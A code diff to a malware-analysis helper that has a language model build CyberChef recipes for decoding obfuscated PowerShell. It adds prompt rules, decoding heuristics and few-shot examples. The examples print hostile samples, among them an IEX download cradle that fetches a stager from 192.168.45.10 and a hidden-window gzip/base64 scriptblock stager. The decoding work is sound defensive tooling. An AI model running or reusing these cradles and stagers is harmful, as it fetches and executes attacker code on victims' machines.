@@ -26,12 +26,16 @@ _TTY     = sys.stdout.isatty()
 # entries here; compute_confidence() reads them at the end of the run.
 _SIGNALS: list = []
 
-def _signal(name: str, impact: int, msg: str) -> None:
+def _signal(name: str, impact: int, msg: str, action: str | None = None) -> None:
     """
     Record a confidence signal. `impact` is points added to the 100-point baseline
-    (negative = problem). Also surfaces as [INFO] when --verbose.
+    (negative = problem). `action` is an optional short imperative that maps the
+    diagnostic to a concrete fix the analyst can apply in CyberChef without
+    re-running SousChef (e.g. "Disable op 3 (Decode text)"). Surfaced separately
+    by print_confidence as a "Next steps" section. Also surfaces as [INFO] when
+    --verbose.
     """
-    _SIGNALS.append({"name": name, "impact": impact, "msg": msg})
+    _SIGNALS.append({"name": name, "impact": impact, "msg": msg, "action": action})
     if _VERBOSE:
         print(f"[INFO] {msg}")
 
@@ -207,6 +211,7 @@ If an operation takes no arguments, use an empty object: {"op": "Gunzip", "args"
    - IEX / Invoke-Expression = execution sink, NOT an operation, do not add it as a step
    - [char]NNN+[char]NNN+... pattern = decimal charcode obfuscation → Regular expression to extract numbers, then From Charcode
    - $s.Replace('X','Y').Replace('A','B')... pattern = string substitution obfuscation → one Find / Replace op per substitution in order, then From Base64
+   - $a + $b + $c... or 'X' + 'Y' + 'Z'... pattern = PowerShell string concatenation. INSPECT the segments before deciding the recipe: if joined segments read as plaintext PowerShell (commands, URLs, quoted args), the deobfuscation IS the joined plaintext — use Regular expression to extract quoted strings then Find / Replace ops to clean up. Do NOT add From Base64 unless the joined segments are clearly base64-character-only (no spaces, parens, dots, slashes).
    - &($a+$b) or &($variable) = obfuscated execution sink, NOT an operation
 3. PowerShell -EncodedCommand / -enc blobs are ALWAYS UTF-16LE base64. The recipe for the outer layer is ALWAYS these two ops in sequence:
    {"op": "From Base64", "args": {"alphabet": "A-Za-z0-9+/=", "remove_non_alphabet_chars": true, "strict_mode": false}},
@@ -218,10 +223,23 @@ If an operation takes no arguments, use an empty object: {"op": "Gunzip", "args"
 6. CRITICAL: Only include operations you can directly justify from evidence in the input. Do NOT speculate or guess at additional layers. If the final decoded output would be plaintext, a script, or a command — stop there. Adding unwarranted steps is worse than stopping early.
 7. For XOR ops, extract the exact key from the input (e.g. $k=0x5A → key is "5A", $k=90 → key is "5A"). XOR uses positional array args:
    {"op": "XOR", "args": [{"option": "Hex", "string": "<key_hex>"}, "Standard", false]}
-9. For From Base64, use args: {"alphabet": "A-Za-z0-9+/=", "remove_non_alphabet_chars": true, "strict_mode": false}
-10. For Find / Replace, use args: {"find": "<regex>", "type": "Regex", "replace": "<replacement>", "case_insensitive": true, "multiline": true, "dot_all": false}
-11. If the full deobfuscation chain cannot be determined from static analysis alone, produce the recipe for the layers you CAN determine and add a Comment op at the end explaining what remains unclear.
+8. For From Base64, use args: {"alphabet": "A-Za-z0-9+/=", "remove_non_alphabet_chars": true, "strict_mode": false}
+9. For Find / Replace, use args: {"find": "<regex>", "type": "Regex", "replace": "<replacement>", "case_insensitive": true, "multiline": true, "dot_all": false}
+10. If the full deobfuscation chain cannot be determined from static analysis alone, produce the recipe for the layers you CAN determine and add a Comment op at the end explaining what remains unclear.
+11. **Uncertainty exit — when no obfuscation primitive matches the input, return a Comment-only recipe instead of guessing.** Before producing a recipe, scan the input for primitives covered by the few-shot examples below: `FromBase64String` / `-EncodedCommand`, `[char]NNN` decimal charcode, hex blobs (`0x4d,0x5a,...` or `4d-5a-90-...`), `''+''` concatenation with `-f` format-string, `.Replace().Replace()...` chains, `GzipStream`/`DeflateStream`, AES/RC4 crypto setup, ROT13 arithmetic (`+13)%26`), URL-encoded base64 (`%3D`, `%2F`), reversed base64 (`[[-1..-N]]`), substitution like `@@→+`/`!!→/`, etc. If NONE of those are present, DO NOT pattern-match against the most-superficially-similar few-shot — that produces a recipe that runs in CyberChef but yields useless output, and the analyst wastes time figuring out why. Return exactly: `[{"op": "Comment", "args": ["No CyberChef-decodable obfuscation primitive recognized in the input. <One sentence on what you DO observe.> Verify the input is actually obfuscated, or use a tool appropriate to what you see (sandbox detonation, language-specific deobfuscator, disassembler, etc.)."]}]`. Replace `<...>` with a brief specific observation, for example: "Input appears to be plaintext PowerShell with no encoded blobs"; "Input is a bash command using `$IFS=...$((...))` arithmetic substitution — out of scope for CyberChef ops"; "Input is binary/OOXML content, not text-based obfuscation"; "Input is a hex string but no XOR/AES key is visible in surrounding context". This rule complements rule 10: rule 10 is "partial recipe + Comment when SOME layers are unclear"; this rule is "Comment-only when NO layers are recognizable." When in doubt, prefer this exit over an emitted guess.
 12. Never hallucinate operation names. If you are unsure, use a Comment op to flag it instead.
+13. **PowerShell `-c` (NOT `-EncodedCommand`) with `''+''` concatenation and a trailing `-f` format-string operator is NOT a base64 outer wrapper.** The visible input is plaintext PowerShell source; the encoded blob is hidden INSIDE format-string-assembled literals. Signature: many `''+''` joins, `{0}` / `{1}` / `{N}` placeholders inside the quoted chunks, and a closing `-f''X'',''Y'',...` operator that supplies the substitution values. Do NOT start the recipe with `From Base64` or `Decode text UTF-16LE`. The outer chain is: `Find / Replace` regex `''\\s*\\+\\s*''` → empty (collapses the concatenations), then one `Find / Replace` per placeholder appearing IN THE LONG BASE64 CHUNK (NOT every `-f` in the input), then `Regular expression [A-Za-z0-9+/]{20,}={0,2}` to extract the assembled blob, then continue with `From Base64` / `Gunzip` / etc. for the inner payload.
+
+**Scope is critical:** each `-f` operator is scoped to its OWN parenthesized expression. A real stager will have several `-f` operators wrapping short variable-name fragments (assembling `EnableScriptBlockLogging`, `System.Management.Automation.AmsiUtils`, etc.) — those `{N}` substitutions are LOCAL to those small expressions and DO NOT appear in the long base64 chunk. Look at the long base64 chunk, see which `{N}` placeholders actually appear inside it, and add Find / Replace ops ONLY for those. The values come from the SINGLE `-f` operator immediately following that long base64 chunk's closing parenthesis. Almost always this is just `{0}` and `{1}` (used to hide `=` padding and a frequent base64 letter like `y`). Do NOT flatten every `-f` in the input into a global substitution table — a recipe with 8+ Find / Replace ops is over-substituting.
+
+**Use `[A-Za-z0-9+/]{100,}={0,2}` (NOT `{20,}`) for the regex extraction step in this pattern.** The surrounding PowerShell script contains many incidental identifiers in the base64 alphabet (`cachedGroupPolicySettings`, `RedirectStandardOutput`, member names assembled by other `-f` operators, etc.) that match the looser `{20,}` regex and produce multiple bogus matches. CyberChef concatenates the match list before From Base64, so a single bogus match poisons the decode and Gunzip fails with "invalid file signature". The long chunk in these stagers is always hundreds of chars; {100,} reliably picks only the real blob. See the dedicated example below.
+14. **Multi-layer wrappers ANTICIPATE inner layers — do not stop at `Decode text`.** When the input shows substitution + base64 + UTF-16LE chain (Empire-style stagers, multi-variable concat into FromBase64String + Unicode.GetString, etc.), the decoded text is almost always a STAGER, not the final payload. Empire and similar frameworks consistently wrap an inner `FromBase64String('H4sI...')` + `GzipStream(Decompress)` layer, and the gunzipped payload is then XOR'd with a single-byte key. Continue the recipe past `Decode text` with: `Regular expression` (to extract the inner base64) + `From Base64` + `Gunzip` + `XOR`. The XOR key is the value of `$k = 0xNN` (or similar single-byte assignment) declared in the visible decoded stager — INCLUDE THIS EVEN IF YOU DON'T SEE EXPLICIT `-bxor`, because the actual XOR loop is often inside the gzipped content. Adding the XOR speculatively is safer than missing it; the analyst can disable that op in the browser if the gunzipped output is already plaintext. Stopping at `Decode text` (or at `Gunzip` without XOR) for a heavily-obfuscated input is leaving the job half-done.
+
+15. **cmd.exe DOSfuscation (Bohannon-style) is OUT OF SCOPE — return a `Comment` op explaining the limitation, do not guess at a base64/gzip/XOR recipe.** Signature: input begins with `cmd.exe` / `CMd.exe` / `cmd /c` (case-insensitive), high `^` density (cmd's escape character — typically 20%+ of total chars), often with `/V:/C` (delayed-expansion enable), escaped tokens like `^se^t` (=`set`), `^c^m^d`, and runtime assembly via `SET` commands and `!var:~start,len!` substring extraction. Deobfuscating this requires cmd.exe parser semantics (escape stripping is easy, but executing `SET` assignments, resolving delayed expansion, and FOR-loop iteration are NOT operations CyberChef has). Producing a base64-style recipe for this input is always wrong. Instead, return exactly: `[{"op": "Comment", "args": ["Input appears to be cmd.exe DOSfuscation (Bohannon-style escape + SET + delayed-expansion obfuscation). CyberChef cannot deobfuscate cmd.exe runtime semantics. Use a dedicated tool: Mandiant cmd-deobfuscator (github.com/mandiant/flare-cmd-deobfuscator), or run Invoke-DOSfuscation's reverser, or detonate in a cmd.exe sandbox."]}]`. The analyst gets a clear handoff instead of a misleading guess.
+
+16. **`DeflateStream` / `GzipStream` + `StreamReader` output is already text — do NOT append `Decode text` unless the source explicitly uses `Unicode.GetString` or `[Text.Encoding]::Unicode`.** The encoding is whatever the source code says: `[Text.Encoding]::ASCII` → bytes ARE ASCII text, no Decode text op; `[Text.Encoding]::UTF8` → no Decode text op (CyberChef's default rendering is UTF-8); `[Text.Encoding]::Unicode` (or `Unicode.GetString`) → Decode text UTF-16LE IS warranted. A common failure mode is appending `Decode text UTF-16LE` after `Raw Inflate` / `Gunzip` reflexively because the input is "a PowerShell stager"; that op then re-interprets ASCII byte pairs as UTF-16 codepoints and produces garbage CJK glyphs in the output. `Decode text UTF-16LE` belongs with `-EncodedCommand` and `Unicode.GetString` patterns specifically — not with every PowerShell decompression chain.
+
+17. **Don't confuse PowerShell `-c '<readable code>'` with `-EncodedCommand <one base64 token>`.** `-EncodedCommand` (or `-enc`) is followed by a single contiguous base64 string with no spaces, quotes, or operators — that IS UTF-16LE base64 and the recipe starts `From Base64 + Decode text UTF-16LE`. `-c` is followed by readable PowerShell source in single quotes — variables, operators, doubled `''` quotes, usually `''+''` concatenation and a trailing `-f` format-string. The two outer recipes are completely different. Never start a `-c '...'` payload with `From Base64`. If you see `''+''` joins or `-f''X'',''Y''` anywhere in the input, the wrapper is plaintext PowerShell, not base64.
 
 ## Common mistakes to AVOID
 
@@ -238,6 +256,12 @@ These patterns are wrong nearly 100% of the time. Do not produce them.
 5. **Multi-byte XOR keys**: When `$k = [byte[]](0xAA,0xBB,0xCC)`, concatenate the bytes into one hex string (here: `"AABBCC"`). CyberChef's `XOR` automatically cycles through a multi-byte hex key — there is no separate "key length" or "rolling key" parameter to set.
 
 6. **Don't add ops without direct evidence in the input.** High-entropy output is not evidence of XOR. Hex-looking output is not evidence of `From Hex`. Stop the chain when the visible obfuscation is undone.
+
+7. **PowerShell string concatenation (`$a + $b + $c`, or `'AB' + 'CD' + 'EF'`) is NOT inherently base64.** Read the segments before deciding. If they form readable text — spaces, parens, slashes, dots, recognizable PowerShell tokens like `IEX`, `New-Object`, `http://` — the deobfuscation is the joined plaintext, NOT a base64 decode. Use Regular expression + Find / Replace to extract and join the quoted segments. Only reach for From Base64 when the joined string is clearly base64-character-only.
+
+8. **ROT13 is recognizable from arithmetic, not from a "ROT13" keyword.** When you see character-code math like `(([int]$_ - 65) + 13) % 26` or `(([int]$_ - 97) + 13) % 26` — the `+ 13) % 26` pattern operating on letters — that IS ROT13. Add the `ROT13` op (it's its own inverse). Common placement: between the Regular expression that extracts the rot13'd base64 and the From Base64 that decodes it. Without ROT13 in the recipe, the From Base64 will decode shifted alphabet chars and produce garbage that breaks every downstream op (Gunzip will fail, XOR will run on nothing).
+
+9. **URL-encoded blobs (`%3D`, `%2F`, `%2B` in the input)** = URL Decode is the FIRST op. `%3D` is `=`, `%2F` is `/`, `%2B` is `+` — all base64 characters that got percent-encoded somewhere in transit (HTTP capture, URL parameter, etc.). Add `URL Decode` before any base64 decoding.
 
 ## Example: base64+gzip PowerShell dropper (New-Object pattern)
 Input: $d = [System.Convert]::FromBase64String("H4sIAAAAAAAA/..."); $ms = New-Object System.IO.MemoryStream(,$d); $gs = New-Object System.IO.Compression.GzipStream($ms,[System.IO.Compression.CompressionMode]::Decompress); $sr = New-Object System.IO.StreamReader($gs); IEX $sr.ReadToEnd()
@@ -391,6 +415,135 @@ Recipe:
 [
   {"op": "From Hex", "args": {"delimiter": "Auto"}},
   {"op": "XOR", "args": [{"option": "Hex", "string": "4B337A"}, "Standard", false]}
+]
+
+## Example: Empire-style multi-layer stager (substitution + base64 + UTF-16LE wrapping inner base64+gzip)
+Input:
+$s1 = 'JABrAD0AMAB4ADQAQQA7ACQAZAA9AFsAQwBvAG4AdgBlAHIAdABdADoAOgBGAHIAbwBtAEIAYQBzAGUANgA0AFMAdAByAGkAbgBnACgAJwBIADQAcwBJAEEATAB4AGUALwAyAGsAQwAvACcAKQA7ACQAbQ=='
+$s2 = 'BzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAE0AZQBtAG8AcgB5AFMAdAByAGUAYQBtACgALAAkAGQAKQA7ACQAZwBzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAEMAbwBtAHAAcgBlAHMAcwBpAG8AbgAuAEcAegBpAHAAUwB0AHIAZQBhAG0AKAAkAG0AcwAsAFsASQBPAC4AQwBvAG0AcAByAGUAcwBzAGkAbwBuAC4AQwBvAG0AcAByAGUAcwBzAGkAbwBuAE0AbwBkAGUAXQA6ADoARABlAGMAbwBtAHAAcgBlAHMAcwApADsASQBFAFgAIAAkAHMAcgAuAFIAZQBhAGQAVABvAEUAbgBkACgAKQA='
+$b = ($s1 + $s2) -replace '@@','+'  -replace '!!','/'
+$decoded = [System.Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($b))
+Invoke-Expression $decoded
+
+Reasoning: Classic Empire-style multi-layer stager. Recognize the shape:
+- Base64 split across two variables ($s1 + $s2) to break signature scanners
+- @@→+ and !!→/ substitution (often no-op on a given sample but always in the wrapper)
+- Unicode.GetString = UTF-16LE
+- Invoke-Expression of the decoded text → the decoded result is itself a STAGER, not the final payload
+The decoded stager almost always has the same shape: `$k = 0xNN; ... FromBase64String('H4sI...') ... GzipStream(Decompress) ... IEX`. That `$k = 0xNN` line is an XOR key — Empire stagers XOR the gunzipped payload before IEX, in code paths that may be hidden inside the gzipped content itself. ALWAYS include an XOR step with that key when you see this stager pattern, even if you don't see explicit `-bxor` in the visible decoded code.
+
+Outer layers (4 ops):
+- Find / Replace @@→+
+- Find / Replace !!→/
+- From Base64
+- Decode text UTF-16LE
+
+Inner layers (4 ops, anticipated from Empire's consistent tradecraft — the decoded stager will contain `$k = 0xNN` + FromBase64String + GzipStream):
+- Regular expression to extract the inner base64 blob (gzip-prefixed strings start with H4sI)
+- From Base64
+- Gunzip
+- XOR with the single-byte key declared by the stager (here: 0x4A)
+
+Total: 8 ops. If after running you find the gunzipped output is already plaintext, disable the trailing XOR op in CyberChef — including it speculatively when you see `$k = 0xNN` is safer than missing it.
+
+Recipe:
+[
+  {"op": "Find / Replace", "args": [{"option": "Regex", "string": "@@"}, "+", true, false, true, false]},
+  {"op": "Find / Replace", "args": [{"option": "Regex", "string": "!!"}, "/", true, false, true, false]},
+  {"op": "From Base64", "args": {"alphabet": "A-Za-z0-9+/=", "remove_non_alphabet_chars": true, "strict_mode": false}},
+  {"op": "Decode text", "args": ["UTF-16LE (1200)"]},
+  {"op": "Regular expression", "args": ["User defined", "[A-Za-z0-9+/]{20,}={0,2}", true, true, false, false, false, false, "List matches"]},
+  {"op": "From Base64", "args": {"alphabet": "A-Za-z0-9+/=", "remove_non_alphabet_chars": true, "strict_mode": false}},
+  {"op": "Gunzip", "args": {}},
+  {"op": "XOR", "args": [{"option": "Hex", "string": "4A"}, "Standard", false]}
+]
+
+## Example: PowerShell -c stager with -f format-string + ''+'' concatenation hiding base64+gzip
+Input:
+powershell.exe -nop -w hidden -noni -c if([IntPtr]::Size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\\syswow64\\WindowsPowerShell\\v1.0\\powershell.exe'};$s=New-Object System.Diagnostics.ProcessStartInfo;$s.FileName=$b;$s.Arguments='-noni -nop -w hidden -c &([scriptblock]::create((New-Object System.IO.StreamReader(New-Object System.IO.Compression.GzipStream((New-Object System.IO.MemoryStream(,[System.Convert]::FromBase64String(((''H4sIAGP9HmkCA71W+2/aSBD+vVL/B6tCwqgEm0eb''+''h1Tp1iaOaWJi3q+i02IvZsvaS+wFQh//+82CndBr0sud1LNEso+Z2dlvvpnZ+Tr{1}BOWREvS+JKH{1}9fUrJf1cHONQUXOz8axbVHLUJmHhcTe3qSgfFHWCVqs6DzGNphcX5jqOSSQO89IVEShJSDhjlCRqQfmmDBYkJie3s8/EE8pXJfdn6YrxGWap2M7E3oIoJ{1}j{1}5d4N97D0rNRZMSrU/KdP+cLkpDwtXd6tMUvUfGeXCBKWfMb{1}BeV7QR7Y3a2ImneoF/OEz0VpQKNqpdSLEjwnTbC2IQ4RC+4nebjK42ViItZxJO8kjRxE1DwM3Zh7''+''{1}PdjkiT5ojKR5ifT6R/qJD27vY4EDUmpEQkS81WHxBvqkaRk48hnpE3mU9DqiJhGwbRQALENXxI1F60ZK{1}r/xozaJNsMuZcqqcdKIOWKuFCEgP50S4f7a0YOevkn3NxToABfRgMA77vEb56Rh7TNz+wJ8jwuZN9kv0PAZdXlCd1rf1D0ouLA8VjweAfTXDdek8L0AXAld+cUX2qrnCmCmmC9O1ia9Dn1p48Gfgh+btNslaXQ81SukzmNSH0X{0}{0}'')-f''='',''y'')))),[System.IO.Compression.CompressionMode]::Decompress))).ReadToEnd()))';$s.UseShellExecute=$false;$p=[System.Diagnostics.Process]::Start($s);
+
+Reasoning: This is `powershell.exe -c '<plaintext PS source>'`, NOT `-EncodedCommand`. The visible text is readable PowerShell — `if`, `New-Object`, `[scriptblock]::create`, etc. Do NOT start with `From Base64` / `Decode text UTF-16LE` — there is no base64 outer wrapper. The encoded blob is hidden inside a format-string assembly: many `''+''` concatenations splitting a base64 string into chunks, with `{0}` / `{1}` placeholders that the trailing `-f''='',''y''` operator replaces at runtime (`{0}` → `=`, `{1}` → `y` — positional, in declaration order).
+
+**Scope check before generating Find / Replace ops:** Identify the LONG base64 chunk (the giant one starting `''H4sI...''` — gzip-prefixed, hundreds of chars long) and look at WHICH `{N}` placeholders appear inside IT specifically. Here only `{0}` and `{1}` appear inside the long chunk. The full input ALSO has other `-f` operators wrapping short variable-name builders elsewhere (e.g. `(...''En''+''{2}bl{3}Scr''+...)-f''t'',''B'',''a'',''e''` is building the string "EnableScriptBlockLogging" — not part of the base64). Those `-f` operators are scoped to their own parenthesized expressions; their `{2}`/`{3}`/etc substitutions DO NOT appear in the long base64 and adding Find / Replace ops for them is wrong (bloats the recipe with no effect and produces an unwieldy CyberChef URL). Add ops ONLY for the placeholders that show up inside the long chunk.
+Outer chain to recover the inner blob:
+1. Find / Replace regex `''\\s*\\+\\s*''` → empty: collapses every `''+''` join so the chunks merge.
+2. Find / Replace regex `\\{0\\}` → `=` (the first `-f` argument). Required to restore the `=` padding chars at end of base64.
+3. Find / Replace regex `\\{1\\}` → `y` (the second `-f` argument).
+4. Regular expression `[A-Za-z0-9+/]{100,}={0,2}` to extract the now-clean base64 blob. **Use a {100,} minimum here, NOT the usual {20,}.** PowerShell stagers contain many incidental identifiers in the base64 alphabet (e.g. `cachedGroupPolicySettings`, `RedirectStandardOutput`, member names assembled by other `-f` operators) that match `{20,}` and produce 3+ bogus matches. CyberChef's "List matches" then concatenates them all and feeds the garbage into From Base64, which silently produces non-gzip bytes and Gunzip fails with "invalid file signature". The long chunk in these stagers is always hundreds of chars, so {100,} reliably picks only the right blob.
+Inner chain (visible from `FromBase64String(...) → GzipStream(Decompress) → ReadToEnd → scriptblock::create`):
+5. From Base64
+6. Gunzip
+The gunzipped output is the next-stage PowerShell script. There is NO XOR — `[scriptblock]::create` is the execution sink directly off the gunzipped text. Do not add an XOR speculatively here; the `$k = 0xNN` Empire heuristic does not apply.
+
+Recipe:
+[
+  {"op": "Find / Replace", "args": [{"option": "Regex", "string": "''\\s*\\+\\s*''"}, "", true, false, true, false]},
+  {"op": "Find / Replace", "args": [{"option": "Regex", "string": "\\{0\\}"}, "=", true, false, true, false]},
+  {"op": "Find / Replace", "args": [{"option": "Regex", "string": "\\{1\\}"}, "y", true, false, true, false]},
+  {"op": "Regular expression", "args": ["User defined", "[A-Za-z0-9+/]{100,}={0,2}", true, true, false, false, false, false, "List matches"]},
+  {"op": "From Base64", "args": {"alphabet": "A-Za-z0-9+/=", "remove_non_alphabet_chars": true, "strict_mode": false}},
+  {"op": "Gunzip", "args": {}}
+]
+
+## Example: HTTP-captured payload with URL-encoded base64 + UTF-16LE + ROT13 + base64 + gzip + XOR
+Input:
+$p = 'JABy...NN0%3D%3D'
+$b = [Convert]::FromBase64String([System.Uri]::UnescapeDataString($p))
+$s = [System.Text.Encoding]::Unicode.GetString($b)
+Invoke-Expression $s
+
+The decoded $s contains (this is the inner stager):
+$r = '<rot13-applied base64 string>'
+$b = [Convert]::FromBase64String(-join($r.ToCharArray()|%{
+    if($_ -match '[a-zA-Z]'){
+        [char]((([int]$_-if($_ -cmatch '[a-z]'){97}else{65})+13)%26+(if($_ -cmatch '[a-z]'){97}else{65}))
+    }else{$_}}))
+$ms=New-Object IO.MemoryStream(,$b);$gs=New-Object IO.Compression.GzipStream($ms,...Decompress);$sr=New-Object IO.StreamReader($gs);$dec=$sr.ReadToEnd()
+$k=0x56
+$xb=[Encoding]::Latin1.GetBytes($dec); $out=[byte[]]::new($xb.Length)
+for($i=0;$i -lt $xb.Length;$i++){$out[$i]=$xb[$i] -bxor $k}
+IEX([Encoding]::UTF8.GetString($out))
+
+Reasoning: Three obfuscation tricks layered. Recognize each:
+1. **`%3D` / `%2F` / `%2B` in the input** = URL-encoded base64. Add `URL Decode` first to undo it.
+2. **`Unicode.GetString` (or `Encoding.Unicode`)** = UTF-16LE decoding. Outer recipe is `URL Decode → From Base64 → Decode text UTF-16LE`.
+3. **`((... - 65) + 13) % 26` or `((... - 97) + 13) % 26` arithmetic on character codes** = ROT13 obfuscation. The signature is the `+ 13) % 26` modular-arithmetic-on-letters pattern. ROT13 is its own inverse — apply CyberChef's `ROT13` op AFTER extracting the inner base64 and BEFORE decoding it. Without this op the next From Base64 will produce garbage.
+4. **`$k = 0xNN` + GzipStream** = the inner payload is gzip-compressed and XOR'd with the single byte. Same pattern as Empire stagers — include the XOR even without explicit `-bxor` in the visible code.
+
+8-op chain: URL Decode → From Base64 → Decode text → Regex → ROT13 → From Base64 → Gunzip → XOR.
+
+Recipe:
+[
+  {"op": "URL Decode", "args": {}},
+  {"op": "From Base64", "args": {"alphabet": "A-Za-z0-9+/=", "remove_non_alphabet_chars": true, "strict_mode": false}},
+  {"op": "Decode text", "args": ["UTF-16LE (1200)"]},
+  {"op": "Regular expression", "args": ["User defined", "[A-Za-z0-9+/]{20,}={0,2}", true, true, false, false, false, false, "List matches"]},
+  {"op": "ROT13", "args": [true, true, false, 13]},
+  {"op": "From Base64", "args": {"alphabet": "A-Za-z0-9+/=", "remove_non_alphabet_chars": true, "strict_mode": false}},
+  {"op": "Gunzip", "args": {}},
+  {"op": "XOR", "args": [{"option": "Hex", "string": "56"}, "Standard", false]}
+]
+
+## Example: PowerShell plaintext string concatenation (multi-variable)
+Input:
+$p1 = 'IE' + 'X' + ' ' + '(Ne' + 'w-'
+$p2 = 'Ob' + 'je' + 'ct' + ' N' + 'et' + '.W'
+$p3 = 'eb' + 'Cl' + 'ie' + 'nt' + ').'
+$p4 = 'Do' + 'wn' + 'lo' + 'ad' + 'St'
+$p5 = 'ri' + 'ng' + '(' + "'" + 'ht'
+$p6 = 'tp' + '://' + '192.168.45.10' + '/stager.ps1' + "'" + ')'
+IEX ($p1 + $p2 + $p3 + $p4 + $p5 + $p6)
+
+Reasoning: Multiple `$pN = 'X' + 'Y' + ...` variable assignments, joined at IEX time. Inspect the segments — they read as plaintext PowerShell when concatenated ('IE'+'X'+' '+... → 'IEX (', 'Do'+'wn'+'lo'+'ad'+'St' → 'DownloadSt'), NOT base64. The deobfuscated form IS the joined plaintext; no From Base64 / From Hex / decryption is appropriate. Build the joined plaintext in CyberChef:
+1. Regular expression extracts every quoted string (handles both ' and ")
+2. Find / Replace strips the surrounding quote characters
+3. Find / Replace strips the line breaks left between matches
+
+Recipe:
+[
+  {"op": "Regular expression", "args": ["User defined", "'([^']*)'|\\"([^\\"]*)\\"", true, true, false, false, false, false, "List matches"]},
+  {"op": "Find / Replace", "args": [{"option": "Regex", "string": "[\\"']"}, "", true, false, true, false]},
+  {"op": "Find / Replace", "args": [{"option": "Regex", "string": "\\\\n"}, "", true, false, true, false]}
 ]
 """
 
@@ -710,8 +863,11 @@ def sanitize_recipe(recipe: list) -> list:
         "From Charcode",   # char obfuscation → plaintext
         "RC4",             # decryption → plaintext
         "From Base32",
-        "ROT13", "ROT47",
         "Caesar Box Cipher",
+        # ROT13/ROT47 deliberately NOT here — they're frequently used as MIDDLE
+        # steps in DFIR chains (rotating obfuscated base64 chars back to clean
+        # base64 before From Base64). Including them here would truncate the
+        # legitimate decoders that follow.
     }
     for i, step in enumerate(recipe):
         if step.get("op") in TERMINAL_OPS:
@@ -770,8 +926,279 @@ def detect_redundant_pairs(recipe: list) -> list:
         if (a, b) in REDUNDANT_PAIRS:
             found.append((i, a, b))
             _signal("redundant_pair", -25,
-                    f"Redundant encoder/decoder pair at op {i}: {a} → {b} is a no-op round-trip")
+                    f"Redundant encoder/decoder pair at op {i}: {a} → {b} is a no-op round-trip",
+                    action=f"Disable either op {i + 1} ({a}) or op {i + 2} ({b}) — they cancel each other out.")
     return found
+
+
+def preview_outer_layers(user_input: str):
+    """
+    Best-effort Python-side decode of the *outer* wrapper (substitution + base64 +
+    UTF-16LE, or PowerShell -EncodedCommand). Returns the decoded text on success,
+    None on failure. Used to enable richer static analysis on what's inside the
+    outer encoded blob — patterns like inner XOR-key declarations, embedded
+    H4sI... gzip blobs, etc. — that the model can't see from the raw input alone.
+    """
+    import re as _re
+    text = user_input
+
+    # Pattern 1: Empire-style $b = ($s1 + $s2) -replace '@@','+' -replace '!!','/'
+    if _re.search(r"-replace\s+'@@'", text) and _re.search(r"-replace\s+'!!'", text):
+        segments = _re.findall(r"\$\w+\s*=\s*'([^']+)'", text)
+        if segments:
+            joined = "".join(segments).replace("@@", "+").replace("!!", "/")
+            try:
+                return base64.b64decode(joined, validate=False).decode("utf-16-le", errors="replace")
+            except Exception:
+                pass
+
+    # Pattern 2: PowerShell -EncodedCommand <base64>
+    m = _re.search(r"(?:-EncodedCommand|-enc(?:odedCommand)?)\s+([A-Za-z0-9+/=]+)", text, _re.IGNORECASE)
+    if m:
+        try:
+            return base64.b64decode(m.group(1), validate=False).decode("utf-16-le", errors="replace")
+        except Exception:
+            pass
+
+    # Pattern 3: $var = '<base64 or URL-encoded base64>'; FromBase64String + Unicode.GetString + IEX
+    # (Common in HTTP-captured payloads where the blob may be URL-encoded.)
+    if "Unicode.GetString" in text and "FromBase64String" in text:
+        m = _re.search(r"""\$\w+\s*=\s*'([A-Za-z0-9+/=%]+)'""", text)
+        if m and len(m.group(1)) > 40:
+            blob = m.group(1).replace("%3D", "=").replace("%2F", "/").replace("%2B", "+")
+            try:
+                return base64.b64decode(blob, validate=False).decode("utf-16-le", errors="replace")
+            except Exception:
+                pass
+
+    return None
+
+
+def detect_missing_xor(user_input: str, recipe: list) -> None:
+    """
+    Heuristic: preview the outer wrapper. If the inner decoded layer declares a
+    single-byte XOR key (`$k = 0x4A` etc.) AND the recipe has Gunzip but no XOR,
+    flag the likely missing XOR step. Empire and similar stagers routinely XOR
+    after Gunzip in code paths that aren't visible in the outer input.
+    """
+    import re as _re
+    inner = preview_outer_layers(user_input)
+    if not inner:
+        return
+    m = _re.search(r"\$\w+\s*=\s*\[?byte\]?\s*0x([0-9a-fA-F]{2})\b", inner)
+    if not m:
+        return
+    key = m.group(1).upper()
+    ops = [s.get("op", "") for s in recipe]
+    if "Gunzip" in ops and "XOR" not in ops:
+        _signal("missing_xor", -15,
+                f"Inner decoded layer declares single-byte key 0x{key} but recipe has Gunzip without XOR — Empire-style stagers commonly XOR the gunzipped payload, in code paths often hidden inside the gzipped content.",
+                action=f"Add an `XOR` op at the end of the recipe with key Hex:{key}, scheme Standard.")
+
+
+def detect_missing_rot13(user_input: str, recipe: list) -> None:
+    """
+    Heuristic: preview the outer wrapper. If the inner decoded layer contains a
+    ROT13 arithmetic signature (`+ 13) % 26` operating on letter ASCII codes)
+    AND the recipe has no ROT13 op, flag the missing step.
+    """
+    import re as _re
+    inner = preview_outer_layers(user_input)
+    if not inner:
+        return
+    # ROT13 signature: arithmetic involving +13 modular 26, on $_ - 65 or $_ - 97
+    has_rot13 = bool(_re.search(r"\+\s*13\s*\)\s*%\s*26", inner)) or \
+                bool(_re.search(r"-\s*(?:65|97)\b[^)]*\+\s*13", inner))
+    if not has_rot13:
+        return
+    ops = [s.get("op", "") for s in recipe]
+    if "ROT13" not in ops:
+        _signal("missing_rot13", -15,
+                "Inner decoded layer contains a ROT13 arithmetic signature (`+13)%26` on letter codes) but recipe has no ROT13 op — the inner base64 is rot13'd, so the next From Base64 will produce garbage.",
+                action="Insert a `ROT13` op immediately before the inner `From Base64` op (the second one in the chain).")
+
+
+def detect_potential_short_stop(recipe: list) -> bool:
+    """
+    Heuristic: a recipe ending at `Decode text` after a multi-layer wrapper
+    (Find/Replace + From Base64 + Decode text) likely stopped at the readable
+    intermediate layer instead of continuing through the inner base64+gzip
+    Empire/EncodedCommand stagers consistently wrap. Records a -15 signal.
+    """
+    ops = [s.get("op", "") for s in recipe]
+    if not ops or ops[-1] != "Decode text":
+        return False
+    has_substitution = any(o == "Find / Replace" for o in ops)
+    has_base64       = "From Base64" in ops
+    if has_substitution and has_base64:
+        _signal("stopped_at_decode", -15,
+                "Recipe ends at 'Decode text' after a multi-layer wrapper — Empire/EncodedCommand stagers usually contain another inner base64+gzip layer. Verify decoded output and consider continuing the chain.")
+        return True
+    return False
+
+
